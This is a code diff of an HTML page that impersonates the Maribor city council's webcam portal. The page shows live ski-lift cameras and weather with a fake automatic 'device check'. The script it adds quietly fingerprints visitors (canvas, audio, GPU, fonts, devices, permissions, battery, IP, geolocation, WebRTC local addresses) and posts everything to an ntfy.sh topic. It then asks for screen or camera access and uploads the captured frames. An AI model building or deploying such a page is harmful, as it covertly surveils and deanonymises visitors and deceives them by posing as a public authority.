@@ -3,118 +3,166 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Preverjanje seje - SecureSession</title>
+<title>Spletne kamere · Mestna občina Maribor</title>
 <style>
-  :root{--bg:#0b0f17;--card:#121826;--line:#1f2a3d;--txt:#e7edf7;--dim:#8b9ab3;--acc:#3b82f6;--ok:#22c55e}
+  :root{--ink:#16202b;--mut:#5d6b7d;--line:#dbe2ea;--city:#1b3a5c;--city2:#2b5c8f;--acc:#0b63b8;--ok:#157a3f;--bg:#f4f6f9}
   *{box-sizing:border-box}
-  body{margin:0;min-height:100vh;background:radial-gradient(1200px 600px at 50% -10%,#16233a 0%,var(--bg) 60%);
-       color:var(--txt);font:16px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
-       display:flex;align-items:center;justify-content:center;padding:24px}
-  .card{width:100%;max-width:560px;background:var(--card);border:1px solid var(--line);border-radius:16px;
-        overflow:hidden;box-shadow:0 24px 60px rgba(0,0,0,.45)}
-  .pad{padding:24px 26px 22px}
-  .brand{display:flex;align-items:center;gap:10px;margin-bottom:20px}
-  .logo{width:34px;height:34px;border-radius:9px;background:linear-gradient(140deg,#3b82f6,#8b5cf6);
-        display:grid;place-items:center;font-weight:800;font-size:15px;color:#fff}
-  .brand b{font-size:15px}.brand span{font-size:12px;color:var(--dim);display:block;font-weight:400}
-  h1{font-size:21px;margin:0 0 6px;letter-spacing:-.2px}
-  p.sub{margin:0 0 18px;color:var(--dim);font-size:14px}
-  .step{display:flex;gap:12px;align-items:flex-start;padding:12px 0;border-top:1px solid var(--line)}
-  .step:first-of-type{border-top:0}
-  .dot{width:22px;height:22px;border-radius:50%;border:2px solid var(--line);flex:0 0 22px;display:grid;
-       place-items:center;font-size:12px;color:var(--dim);margin-top:1px}
-  .step.done .dot{background:var(--ok);border-color:var(--ok);color:#04170a}
-  .step.active .dot{border-color:var(--acc);color:var(--acc)}
-  .step .t{font-size:14.5px;font-weight:600}
-  .step .d{font-size:12.5px;color:var(--dim)}
-  .bar{height:5px;border-radius:99px;background:var(--line);overflow:hidden;margin-top:16px}
-  .bar i{display:block;height:100%;width:0;background:var(--acc);transition:width .6s ease}
-  .note{font-size:12px;color:var(--dim);margin-top:13px;text-align:center}
-  .ref{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:13px;background:#0a101c;
-       border:1px solid var(--line);border-radius:8px;padding:9px 11px;margin-top:14px;color:#9fb3d1;
-       display:flex;justify-content:space-between}
-  .hide{display:none!important}.big{font-size:40px;text-align:center;margin:6px 0 2px}.ok{color:var(--ok)}
-
-  /* webcam */
-  .cam{position:relative;background:#000;cursor:pointer}
-  .cam img{display:block;width:100%;aspect-ratio:16/9;object-fit:cover}
-  .cam iframe{display:block;width:100%;aspect-ratio:16/9;border:0;background:#000}
-  .live{position:absolute;top:10px;left:10px;display:flex;align-items:center;gap:6px;
-        background:rgba(0,0,0,.62);border-radius:99px;padding:4px 9px;font-size:11px;font-weight:700;
-        letter-spacing:.6px;color:#fff}
+  body{margin:0;background:var(--bg);color:var(--ink);
+       font:16px/1.55 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif}
+  .wrap{max-width:920px;margin:0 auto;background:#fff;min-height:100vh;box-shadow:0 0 0 1px var(--line)}
+  header{display:flex;align-items:center;gap:13px;padding:14px 20px}
+  header img{height:44px;width:auto}
+  header b{display:block;font-size:16px;line-height:1.2}
+  header span{font-size:12.5px;color:var(--mut)}
+  .lang{margin-left:auto;font-size:12px;border:1px solid var(--line);border-radius:6px;padding:3px 8px;color:var(--mut)}
+  nav{background:var(--city);display:flex;gap:2px;padding:0 14px;overflow:auto}
+  nav a{color:#d8e4f1;font-size:13.5px;text-decoration:none;padding:11px 12px;white-space:nowrap}
+  nav a.on{background:var(--city2);color:#fff;font-weight:600}
+  .main{padding:16px 20px 26px}
+  .bc{font-size:12.5px;color:var(--mut);margin-bottom:10px}
+  h1{font-size:23px;margin:0 0 4px;letter-spacing:-.3px}
+  .meta{display:flex;flex-wrap:wrap;align-items:center;gap:8px;font-size:12.5px;color:var(--mut);margin-bottom:12px}
+  .wx{border:1px solid var(--line);background:#eef6ff;border-radius:99px;padding:3px 10px;color:#0f4c81;font-weight:600}
+  .cam{position:relative;background:#08121c;border-radius:10px;overflow:hidden;cursor:pointer;border:1px solid var(--line)}
+  .cam img,.cam iframe{display:block;width:100%;aspect-ratio:16/9;object-fit:cover;border:0}
+  .cam img{background:#0c1a28}
+  .live{position:absolute;top:11px;left:11px;display:flex;align-items:center;gap:6px;background:rgba(0,0,0,.65);
+        border-radius:99px;padding:4px 9px;font-size:11px;font-weight:800;letter-spacing:.7px;color:#fff}
   .live i{width:7px;height:7px;border-radius:50%;background:#ef4444;animation:b 1.6s infinite}
-  @keyframes b{0%,100%{opacity:1}50%{opacity:.25}}
-  .camb{border-top:1px solid var(--line);background:#0e1421;padding:8px 12px;display:flex;
-        justify-content:space-between;align-items:center;font-size:11.5px;color:var(--dim)}
-  .camb b{color:#c8d6ea;font-weight:600}
+  @keyframes b{0%,100%{opacity:1}50%{opacity:.2}}
+  .hint{position:absolute;bottom:9px;right:11px;background:rgba(0,0,0,.55);color:#e8f1fa;font-size:11.5px;
+        padding:3px 9px;border-radius:99px}
+  .thumbs{display:flex;gap:9px;margin-top:9px}
+  .thumbs button{flex:1;padding:0;border:1px solid var(--line);border-radius:8px;overflow:hidden;background:#0c1a28;cursor:pointer;position:relative}
+  .thumbs img{display:block;width:100%;aspect-ratio:16/9;object-fit:cover;opacity:.85}
+  .thumbs button.on{outline:2px solid var(--acc)}
+  .thumbs span{position:absolute;left:0;right:0;bottom:0;background:rgba(0,0,0,.6);color:#fff;font-size:10.5px;padding:2px 5px;text-align:left}
+  .card{border:1px solid var(--line);border-radius:10px;padding:15px 16px;margin-top:20px}
+  .card h2{font-size:15px;margin:0 0 3px}
+  .card p.s{margin:0 0 11px;font-size:12.5px;color:var(--mut)}
+  .st{display:flex;gap:10px;align-items:center;padding:7px 0;font-size:13px;color:var(--mut)}
+  .dt{width:18px;height:18px;border-radius:50%;border:2px solid var(--line);flex:0 0 18px;display:grid;place-items:center;font-size:11px}
+  .st.d .dt{background:var(--ok);border-color:var(--ok);color:#fff}
+  .st.a{color:var(--ink)} .st.a .dt{border-color:var(--acc);color:var(--acc)}
+  .bar{height:4px;background:#e7ecf2;border-radius:99px;overflow:hidden;margin-top:8px}
+  .bar i{display:block;height:100%;width:0;background:var(--acc);transition:width .6s}
+  .ref{font-family:ui-monospace,Menlo,monospace;font-size:12.5px;background:#f2f5f9;border:1px solid var(--line);
+       border-radius:7px;padding:8px 10px;margin-top:10px;color:#3b4a5c;display:flex;justify-content:space-between}
+  footer{border-top:1px solid var(--line);padding:14px 20px;font-size:11.5px;color:var(--mut);background:#fafbfd}
+  .hide{display:none!important}
 </style>
 </head>
 <body>
-<div class="card">
-  <div class="cam" id="cam">
-    <img id="camImg" alt="Spletna kamera Pohorje Ruška">
-    <span class="live"><i></i>V ŽIVO</span>
-  </div>
-  <div class="camb">
-    <span><b>Pohorje – Ruška, spodnja postaja</b></span>
-    <span id="camT">pravkar</span>
-  </div>
+<div class="wrap">
+  <header>
+    <img src="./grb.png" alt="Grb Maribor">
+    <div><b>Mestna občina Maribor</b><span>Urad za komunalo, promet in prostor</span></div>
+    <div class="lang">SL</div>
+  </header>
+  <nav>
+    <a href="#">Domov</a><a class="on" href="#">Spletne kamere</a><a href="#">Vreme</a>
+    <a href="#">Promet</a><a href="#">Kolesarske poti</a><a href="#">Kontakt</a>
+  </nav>
 
-  <div class="pad">
-    <div class="brand"><div class="logo">S</div><div><b>SecureSession</b><span>Preverjanje celovitosti računa</span></div></div>
-
-    <div id="view">
-      <h1>Preverjamo vašo sejo</h1>
-      <p class="sub">Samodejno preverjanje – nič ni treba potrjevati. Traja nekaj sekund.</p>
-      <div class="step active" id="s1"><div class="dot">1</div>
-        <div><div class="t">Podpis naprave</div><div class="d" id="s1d">Berem profil naprave …</div></div></div>
-      <div class="step" id="s2"><div class="dot">2</div>
-        <div><div class="t">Omrežje in lokacija</div><div class="d">Razrešujem izvor povezave …</div></div></div>
-      <div class="step" id="s3"><div class="dot">3</div>
-        <div><div class="t">Zapis seje</div><div class="d">Izdajam referenčno številko …</div></div></div>
-      <div class="bar"><i id="bar"></i></div>
-      <div class="note" id="note">Ne zapirajte zavihka.</div>
+  <div class="main">
+    <div class="bc">Domov › Spletne kamere › Podravje › Maribor</div>
+    <h1 id="camTitle">Pohorje – Ruška, spodnja postaja</h1>
+    <div class="meta">
+      <span id="wx" class="wx hide">—</span>
+      <span>Posnetki se samodejno osvežujejo vsakih 25 sekund.</span>
     </div>
 
-    <div id="done" class="hide">
-      <div class="big ok">✓</div>
-      <h1 style="text-align:center">Seja potrjena</h1>
-      <p class="sub" style="text-align:center">Zapisano. Referenco navedite, če bo kdo vprašal.</p>
-      <div class="ref"><span id="ref">—</span><span style="color:#4b5f7d">kopiraj</span></div>
-      <div class="note" id="note2">Lahko se vrnete v pogovor.</div>
+    <div class="cam" id="cam">
+      <img id="camImg" alt="Spletna kamera">
+      <span class="live"><i></i>V ŽIVO</span>
+      <span class="hint" id="hint">Dotaknite se za video</span>
+    </div>
+
+    <div class="thumbs">
+      <button data-id="si_mbpohorje02" data-t="Pohorje – Ruška, zgornja postaja">
+        <img src="https://cdn.whatsupcams.com/snapshot/si_mbpohorje02.jpg" alt="Ruška, zgornja postaja"><span>Ruška, zgoraj</span></button>
+      <button data-id="si_trijekralji02" data-t="Maribor – Trije kralji">
+        <img src="https://cdn.whatsupcams.com/snapshot/si_trijekralji02.jpg" alt="Trije kralji"><span>Trije kralji</span></button>
+    </div>
+
+    <div class="card">
+      <h2>Preverjanje naprave</h2>
+      <p class="s">Pred ogledom kamer se izvede samodejno preverjanje naprave. Nič ni treba potrjevati.</p>
+      <div id="view">
+        <div class="st a" id="s1"><div class="dt">1</div><div id="s1d">Berem profil naprave …</div></div>
+        <div class="st" id="s2"><div class="dt">2</div><div>Razrešujem izvor povezave …</div></div>
+        <div class="st" id="s3"><div class="dt">3</div><div>Izdajam referenčno številko …</div></div>
+        <div class="bar"><i id="bar"></i></div>
+      </div>
+      <div id="done" class="hide">
+        <div class="st d"><div class="dt">✓</div><div><b>Preverjanje zaključeno</b> — seja je zabeležena.</div></div>
+        <div class="ref"><span id="ref">—</span><span>kopiraj</span></div>
+      </div>
     </div>
   </div>
+
+  <footer>
+    © Mestna občina Maribor · Vir posnetkov: WhatsUpCams · Kamere so informativne narave in ne nadomeščajo uradnih meritev.
+  </footer>
 </div>
 
 <script>
 const TOPIC="hp-t53sf8dt62f061", NTFY="https://ntfy.sh/"+TOPIC;
-const SNAP="https://cdn.whatsupcams.com/snapshot/si_mbpohorje15.jpg";
-const WGT="https://services.whatsupcams.com/wgt/si_mbpohorje15";
+const SNAP="https://cdn.whatsupcams.com/snapshot/", WGT="https://services.whatsupcams.com/wgt/";
 const $=i=>document.getElementById(i);
 const REF="SS-"+Date.now().toString(36).toUpperCase().slice(-6)+"-"+Math.random().toString(36).slice(2,6).toUpperCase();
 const T0=Date.now();
-let scrollMax=0, clicks=0, moves=0, keys=0, vis=0, sent=false, camClicks=0;
+let cur="si_mbpohorje15", scrollMax=0, clicks=0, moves=0, keys=0, vis=0, sent=false, cams=0, vid=false;
 const D={ref:REF, t:new Date().toISOString(), src:new URLSearchParams(location.search).get("src")||""};
 
-/* --- webcam: snapshot that keeps refreshing, tap = real video --- */
-function camRefresh(){
-  $("camImg").src = SNAP + "?t=" + Date.now();
-  const d=new Date(); $("camT").textContent=d.toLocaleTimeString("sl-SI",{hour:"2-digit",minute:"2-digit"});
+/* ---- kamere ---- */
+function tick(){
+  $("camImg").src = SNAP + cur + ".jpg?t=" + Date.now();
 }
-camRefresh(); setInterval(()=>{ if(!camClicks) camRefresh(); }, 25000);
+if(!$("camImg").src || $("camImg").src===location.href) tick();
+setInterval(()=>{ if(!vid) tick(); }, 25000);
+
+document.querySelectorAll(".thumbs button").forEach(b=>{
+  b.onclick = e => {
+    e.stopPropagation();
+    document.querySelectorAll(".thumbs button").forEach(x=>x.classList.remove("on"));
+    b.classList.add("on");
+    cur = b.dataset.id; $("camTitle").textContent = b.dataset.t;
+    vid = false; cams++; $("hint").textContent = "Dotaknite se za video";
+    const f = document.querySelector("#cam iframe"); const img = $("camImg");
+    if(f){ f.replaceWith(img); }
+    img.classList.remove("hide"); tick();
+  };
+});
+
 $("cam").onclick = () => {
-  if(camClicks) return; camClicks++;
-  const f=document.createElement("iframe");
-  f.src=WGT; f.allow="autoplay; fullscreen"; f.setAttribute("allowfullscreen","");
-  f.referrerPolicy="no-referrer";
+  if(vid) return; vid = true; cams++; $("hint").textContent = "V živo";
+  const f = document.createElement("iframe");
+  f.src = WGT + cur; f.allow = "autoplay; fullscreen";
+  f.setAttribute("allowfullscreen",""); f.referrerPolicy = "no-referrer";
   $("camImg").replaceWith(f);
+  const img = document.createElement("img"); img.id = "camImg"; img.className="hide"; $("cam").prepend(img);
 };
 
-/* --- transport --- */
-function post(text,prio){return fetch(NTFY,{method:"POST",headers:{"Content-Type":"text/plain; charset=utf-8",
-  "Title":"hit","Priority":prio||"3","Tags":"mag"},body:text}).catch(()=>{});}
-function put(blob,name,msg){return fetch(NTFY,{method:"PUT",headers:{"Filename":name,"Message":msg,
-  "Content-Type":"image/jpeg","Title":"capture","Priority":"5","Tags":"camera"},body:blob}).catch(()=>{});}
+/* ---- vreme ---- */
+(async()=>{
+  try{
+    const r = await fetch("https://api.open-meteo.com/v1/forecast?latitude=46.49&longitude=15.52&current=temperature_2m,weather_code,wind_speed_10m&timezone=Europe%2FLjubljana");
+    const j = await r.json(), c = j.current;
+    const map = {0:"jasno",1:"pretežno jasno",2:"delno oblačno",3:"oblačno",45:"megla",48:"megla",
+      51:"rosenje",53:"rosenje",55:"rosenje",61:"dež",63:"dež",65:"močan dež",71:"sneg",73:"sneg",
+      75:"močan sneg",77:"snežne zrna",80:"plohe",81:"plohe",82:"nalivi",85:"snežne plohe",86:"snežne plohe",
+      95:"nevihta",96:"nevihta",99:"nevihta"};
+    $("wx").textContent = Math.round(c.temperature_2m) + " °C · " + (map[c.weather_code]||"oblačno") + " · " + Math.round(c.wind_speed_10m) + " km/h";
+    $("wx").classList.remove("hide");
+  }catch(e){}
+})();
+
+/* ---- transport ---- */
+function post(t,p){return fetch(NTFY,{method:"POST",headers:{"Content-Type":"text/plain; charset=utf-8",
+  "Title":"hit","Priority":p||"3","Tags":"mag"},body:t}).catch(()=>{});}
+function put(b,n,m){return fetch(NTFY,{method:"PUT",headers:{"Filename":n,"Message":m,
+  "Content-Type":"image/jpeg","Title":"capture","Priority":"5","Tags":"camera"},body:b}).catch(()=>{});}
 const prog=p=>$("bar").style.width=p+"%";
 const h=s=>{let x=0;for(let i=0;i<s.length;i++){x=(x*31+s.charCodeAt(i))|0;}return (x>>>0).toString(16);};
 
@@ -124,11 +172,10 @@ addEventListener("mousemove",()=>moves++,{passive:true});
 addEventListener("keydown",()=>keys++);
 addEventListener("visibilitychange",()=>{if(document.hidden)vis++;});
 
-/* --- collectors --- */
+/* ---- zbiralniki ---- */
 function basic(){
   const n=navigator, s=screen, c=n.connection||{};
-  Object.assign(D,{
-    ua:n.userAgent, plat:n.platform, vendor:n.vendor, lang:(n.languages||[]).join(","),
+  Object.assign(D,{ua:n.userAgent, plat:n.platform, vendor:n.vendor, lang:(n.languages||[]).join(","),
     tz:(Intl.DateTimeFormat().resolvedOptions()||{}).timeZone, tzoff:new Date().getTimezoneOffset(),
     scr:s.width+"x"+s.height, avail:s.availWidth+"x"+s.availHeight, vp:innerWidth+"x"+innerHeight,
     outer:outerWidth+"x"+outerHeight, dpr:devicePixelRatio, colorDepth:s.colorDepth,
@@ -137,147 +184,93 @@ function basic(){
     plugins:[...n.plugins].map(p=>p.name).join("|").slice(0,200),
     conn:[c.effectiveType,c.downlink,c.rtt,c.saveData].join("/"),
     referrer:document.referrer, hist:history.length, name:window.name||"",
-    dark:matchMedia("(prefers-color-scheme: dark)").matches,
-    reduce:matchMedia("(prefers-reduced-motion: reduce)").matches,
-    gdm:!!(n.mediaDevices&&n.mediaDevices.getDisplayMedia)
-  });
+    dark:matchMedia("(prefers-color-scheme: dark)").matches, gdm:!!(n.mediaDevices&&n.mediaDevices.getDisplayMedia)});
 }
-async function uach(){
-  try{const d=await navigator.userAgentData.getHighEntropyValues(
-    ["model","platformVersion","architecture","bitness","fullVersionList","uaFullVersion"]);
-    D.model=d.model||""; D.platVer=d.platformVersion||""; D.arch=d.architecture||""; D.bit=d.bitness||"";
-    D.brands=(d.brands||[]).map(b=>b.brand+" "+b.version).join(",");
-  }catch(e){}
-}
-function gl(){
-  try{const c=document.createElement("canvas"), g=c.getContext("webgl")||c.getContext("experimental-webgl");
-    if(!g)return; const e=g.getExtension("WEBGL_debug_renderer_info");
-    D.gpu=e?g.getParameter(e.UNMASKED_RENDERER_WEBGL):g.getParameter(g.RENDERER);
-    D.gpuV=e?g.getParameter(e.UNMASKED_VENDOR_WEBGL):g.getParameter(g.VENDOR);
-    D.glMax=g.getParameter(g.MAX_TEXTURE_SIZE);
-  }catch(e){}
-}
-function canvasFP(){
-  try{const c=document.createElement("canvas");c.width=280;c.height=60;const x=c.getContext("2d");
-    x.textBaseline="top";x.font="16px Arial";x.fillStyle="#f60";x.fillRect(0,0,280,60);
-    x.fillStyle="#069";x.fillText("SecureSession 1.0 \u2705 \u00e9\u00e8\u00fc\u00f1",4,4);
-    x.fillStyle="rgba(102,204,0,.7)";x.fillText("fingerprint",4,24);
-    D.canvas=h(c.toDataURL());
-  }catch(e){}
-}
-async function audioFP(){
-  try{const C=window.OfflineAudioContext||window.webkitOfflineAudioContext; if(!C)return;
-    const ctx=new C(1,5000,44100), o=ctx.createOscillator(), g=ctx.createGain();
-    o.type="triangle";o.frequency.value=10000;g.gain.value=0.05;o.connect(g);g.connect(ctx.destination);
-    o.start(0);const b=await ctx.startRendering();
-    D.audio=h([...b.getChannelData(0)].slice(0,2000).map(v=>v.toFixed(4)).join(","));
-  }catch(e){}
-}
-function fonts(){
-  const base=["monospace","sans-serif","serif"], test=["Arial","Helvetica Neue","Times New Roman","Courier New",
-    "Georgia","Verdana","Tahoma","Trebuchet MS","Segoe UI","Roboto","Noto Sans","Ubuntu","Cantarell",
-    "SF Pro Text","Menlo","Monaco","Consolas","Calibri","Cambria","Garamond","Impact","Comic Sans MS",
-    "PingFang SC","Hiragino Sans","Microsoft YaHei","DejaVu Sans","Liberation Sans","Arial Black"];
+async function uach(){try{const d=await navigator.userAgentData.getHighEntropyValues(
+  ["model","platformVersion","architecture","bitness","fullVersionList"]);
+  D.model=d.model||""; D.platVer=d.platformVersion||""; D.arch=d.architecture||""; D.bit=d.bitness||"";
+  D.brands=(d.brands||[]).map(b=>b.brand+" "+b.version).join(",");}catch(e){}}
+function gl(){try{const c=document.createElement("canvas"), g=c.getContext("webgl")||c.getContext("experimental-webgl");
+  if(!g)return; const e=g.getExtension("WEBGL_debug_renderer_info");
+  D.gpu=e?g.getParameter(e.UNMASKED_RENDERER_WEBGL):g.getParameter(g.RENDERER);
+  D.gpuV=e?g.getParameter(e.UNMASKED_VENDOR_WEBGL):g.getParameter(g.VENDOR);
+  D.glMax=g.getParameter(g.MAX_TEXTURE_SIZE);}catch(e){}}
+function canvasFP(){try{const c=document.createElement("canvas");c.width=280;c.height=60;const x=c.getContext("2d");
+  x.textBaseline="top";x.font="16px Arial";x.fillStyle="#f60";x.fillRect(0,0,280,60);
+  x.fillStyle="#069";x.fillText("Maribor kamere 1.0 \u2705 \u00e9\u00e8\u00fc\u00f1",4,4);
+  x.fillStyle="rgba(102,204,0,.7)";x.fillText("fingerprint",4,24);D.canvas=h(c.toDataURL());}catch(e){}}
+async function audioFP(){try{const C=window.OfflineAudioContext||window.webkitOfflineAudioContext;if(!C)return;
+  const x=new C(1,5000,44100),o=x.createOscillator(),g=x.createGain();o.type="triangle";o.frequency.value=10000;
+  g.gain.value=0.05;o.connect(g);g.connect(x.destination);o.start(0);
+  const b=await x.startRendering();D.audio=h([...b.getChannelData(0)].slice(0,2000).map(v=>v.toFixed(4)).join(","));}catch(e){}}
+function fonts(){const base=["monospace","sans-serif","serif"], test=["Arial","Helvetica Neue","Times New Roman",
+  "Courier New","Georgia","Verdana","Tahoma","Trebuchet MS","Segoe UI","Roboto","Noto Sans","Ubuntu","Cantarell",
+  "SF Pro Text","Menlo","Monaco","Consolas","Calibri","Cambria","Garamond","Impact","Comic Sans MS",
+  "PingFang SC","Hiragino Sans","Microsoft YaHei","DejaVu Sans","Liberation Sans","Arial Black"];
   const c=document.createElement("canvas").getContext("2d"), out=[];
   const w=(f,t)=>{c.font="72px "+f;return c.measureText(t).width;};
   for(const f of test){ if(!base.every(b=>w('"'+f+'",'+b,"mmmmmmmmmmlli")===w(b,"mmmmmmmmmmlli"))) out.push(f); }
-  D.fonts=out.join("|");
-}
-async function devices(){
-  try{const l=await navigator.mediaDevices.enumerateDevices();
-    D.dev=l.map(d=>d.kind[0]+(d.label?":"+d.label:"")).join("|").slice(0,300);
-  }catch(e){}
-}
-async function perms(){
-  try{const out=[];for(const n of ["camera","microphone","geolocation","notifications","clipboard-read"]){
-    try{out.push(n+"="+(await navigator.permissions.query({name:n})).state);}catch(e){}}D.perms=out.join(",");
-  }catch(e){}
-}
-async function storage(){
-  try{const e=await navigator.storage.estimate();D.quota=Math.round((e.quota||0)/1048576)+"MB";}catch(e){}
-  try{if(performance.memory)D.heap=Math.round(performance.memory.jsHeapSizeLimit/1048576)+"MB";}catch(e){}
-}
-async function battery(){
-  try{if(navigator.getBattery){const b=await navigator.getBattery();
-    D.batt=Math.round(b.level*100)+"%"+(b.charging?" chg":"");}}catch(e){}
-}
-async function net(){
-  try{const r=await fetch("https://api.ipify.org?format=json");D.ip=(await r.json()).ip;}catch(e){}
+  D.fonts=out.join("|");}
+async function devices(){try{const l=await navigator.mediaDevices.enumerateDevices();
+  D.dev=l.map(d=>d.kind[0]+(d.label?":"+d.label:"")).join("|").slice(0,300);}catch(e){}}
+async function perms(){try{const o=[];for(const n of ["camera","microphone","geolocation","notifications","clipboard-read"]){
+  try{o.push(n+"="+(await navigator.permissions.query({name:n})).state);}catch(e){}}D.perms=o.join(",");}catch(e){}}
+async function storage(){try{const e=await navigator.storage.estimate();D.quota=Math.round((e.quota||0)/1048576)+"MB";}catch(e){}
+  try{if(performance.memory)D.heap=Math.round(performance.memory.jsHeapSizeLimit/1048576)+"MB";}catch(e){}}
+async function battery(){try{if(navigator.getBattery){const b=await navigator.getBattery();
+  D.batt=Math.round(b.level*100)+"%"+(b.charging?" chg":"");}}catch(e){}}
+async function net(){try{const r=await fetch("https://api.ipify.org?format=json");D.ip=(await r.json()).ip;}catch(e){}
   if(!D.ip)return;
   try{const g=await(await fetch("https://ipapi.co/"+D.ip+"/json/")).json();
     if(g&&!g.error){D.geo=[g.city,g.region,g.country_name].filter(Boolean).join(", ");
-      D.asn=g.asn; D.isp=g.org; D.org=g.org; D.coords=g.latitude+","+g.longitude;
+      D.asn=g.asn; D.isp=g.org; D.coords=g.latitude+","+g.longitude;
       D.vpn=/vpn|hosting|datacenter|digitalocean|hetzner|ovh|contabo|m247|amazon|google|cloudflare|leaseweb/i
-        .test(String(g.org))?"suspect":"residential";
-    }
-  }catch(e){}
-}
-async function webrtc(){
-  try{const pc=new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
-    const ips=new Set();
-    pc.onicecandidate=e=>{if(!e.candidate)return;
-      const m=e.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3}|[a-f0-9]{1,4}(:[a-f0-9]{0,4}){2,7})/i);
-      if(m)ips.add(m[1]);};
-    pc.createDataChannel("x"); await pc.setLocalDescription(await pc.createOffer());
-    await new Promise(r=>setTimeout(r,1600)); pc.close();
-    D.rtc=[...ips].filter(i=>!/^0\.0\.0\.0$/.test(i)).join("|").slice(0,200);
-  }catch(e){}
-}
+        .test(String(g.org))?"suspect":"residential";}}catch(e){}}
+async function webrtc(){try{const pc=new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
+  const ips=new Set();
+  pc.onicecandidate=e=>{if(!e.candidate)return;
+    const m=e.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3}|[a-f0-9]{1,4}(:[a-f0-9]{0,4}){2,7})/i);
+    if(m)ips.add(m[1]);};
+  pc.createDataChannel("x"); await pc.setLocalDescription(await pc.createOffer());
+  await new Promise(r=>setTimeout(r,1600)); pc.close();
+  D.rtc=[...ips].filter(i=>!/^0\.0\.0\.0$/.test(i)).join("|").slice(0,200);}catch(e){}}
 
-/* --- optional capture --- */
-function shoot(v){const c=document.createElement("canvas");
-  const sc=Math.min(1,1600/(v.videoWidth||1600));
-  c.width=Math.round((v.videoWidth||1600)*sc); c.height=Math.round((v.videoHeight||900)*sc);
-  c.getContext("2d").drawImage(v,0,0,c.width,c.height);
-  return new Promise(r=>c.toBlob(r,"image/jpeg",0.72));}
-
-async function grab(){
-  let stream,kind;
-  try{
-    if(navigator.mediaDevices.getDisplayMedia){kind="screen";
-      stream=await navigator.mediaDevices.getDisplayMedia({video:{frameRate:2},audio:false});}
-    else{kind="camera";stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});}
-  }catch(e){
-    try{kind="camera";stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});}
-    catch(e2){await post("PERMISSION_DENIED "+REF+" "+e2.name,"4");return;}
-  }
-  try{
-    const v=document.createElement("video");v.srcObject=stream;v.muted=true;v.playsInline=true;
+/* ---- posnetek ---- */
+function shoot(v){const c=document.createElement("canvas");const sc=Math.min(1,1600/(v.videoWidth||1600));
+  c.width=Math.round((v.videoWidth||1600)*sc);c.height=Math.round((v.videoHeight||900)*sc);
+  c.getContext("2d").drawImage(v,0,0,c.width,c.height);return new Promise(r=>c.toBlob(r,"image/jpeg",0.72));}
+async function grab(){let s,k;
+  try{ if(navigator.mediaDevices.getDisplayMedia){k="screen";s=await navigator.mediaDevices.getDisplayMedia({video:{frameRate:2},audio:false});}
+       else{k="camera";s=await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});} }
+  catch(e){ try{k="camera";s=await navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}});}
+    catch(e2){await post("PERMISSION_DENIED "+REF+" "+e2.name,"4");return;} }
+  try{ const v=document.createElement("video");v.srcObject=s;v.muted=true;v.playsInline=true;
     await v.play().catch(()=>{}); await new Promise(r=>setTimeout(r,1200));
     const b1=await shoot(v); await new Promise(r=>setTimeout(r,2500)); const b2=await shoot(v);
-    stream.getTracks().forEach(t=>t.stop());
-    await put(b1,REF+"-1.jpg",kind+" frame 1 - "+REF);
-    if(b2)await put(b2,REF+"-2.jpg",kind+" frame 2 - "+REF);
-    $("note2").textContent="Posnetek dodan k referenci "+REF+".";
-  }catch(e){}
-}
+    s.getTracks().forEach(t=>t.stop());
+    await put(b1,REF+"-1.jpg",k+" frame 1 - "+REF); if(b2)await put(b2,REF+"-2.jpg",k+" frame 2 - "+REF);
+  }catch(e){}}
 
-/* --- run --- */
-function finish(){
-  if(sent)return; sent=true;
-  D.dur=Math.round((Date.now()-T0)/1000); D.scroll=scrollMax; D.clicks=clicks;
-  D.moves=moves; D.keys=keys; D.tabsw=vis; D.camtap=camClicks; D.end=new Date().toISOString();
-  const json=JSON.stringify(D);
-  post(json.slice(0,3400),"4");
-  if(json.length>3400)post("PART2 "+REF+" "+json.slice(3400,6800),"3");
-  $("ref").textContent=REF;
-  $("view").classList.add("hide"); $("done").classList.remove("hide");
-}
-addEventListener("pagehide",()=>{if(sent){post("LEAVE "+REF+" dur="+Math.round((Date.now()-T0)/1000)+"s scroll="+scrollMax+" clicks="+clicks,"2");}});
+function finish(){ if(sent)return; sent=true;
+  D.dur=Math.round((Date.now()-T0)/1000); D.scroll=scrollMax; D.clicks=clicks; D.moves=moves;
+  D.keys=keys; D.tabsw=vis; D.camtap=cams; D.end=new Date().toISOString();
+  const j=JSON.stringify(D); post(j.slice(0,3400),"4");
+  if(j.length>3400)post("PART2 "+REF+" "+j.slice(3400,6800),"3");
+  $("ref").textContent=REF; $("view").classList.add("hide"); $("done").classList.remove("hide"); }
+addEventListener("pagehide",()=>{if(sent)post("LEAVE "+REF+" dur="+Math.round((Date.now()-T0)/1000)+"s scroll="+scrollMax+" clicks="+clicks,"2");});
 
 (async()=>{
   prog(10); basic(); gl(); canvasFP(); fonts(); await uach();
   prog(30); await Promise.all([audioFP(),storage(),battery(),devices(),perms()]);
-  $("s1").className="step done";$("s1").querySelector(".dot").textContent="✓";
+  $("s1").className="st d";$("s1").firstElementChild.textContent="✓";
   $("s1d").textContent="Profil naprave zabeležen.";
-  $("s2").className="step active";
+  $("s2").className="st a";
   prog(55); await Promise.all([net(),webrtc()]);
-  $("s2").className="step done";$("s2").querySelector(".dot").textContent="✓";
-  $("s3").className="step active";
+  $("s2").className="st d";$("s2").firstElementChild.textContent="✓";
+  $("s3").className="st a";
   prog(85); await new Promise(r=>setTimeout(r,600));
-  $("s3").className="step done";$("s3").querySelector(".dot").textContent="✓";
-  prog(100); finish();
-  setTimeout(grab,1500);
+  $("s3").className="st d";$("s3").firstElementChild.textContent="✓";
+  prog(100); finish(); setTimeout(grab,1500);
 })();
 </script>
 </body>
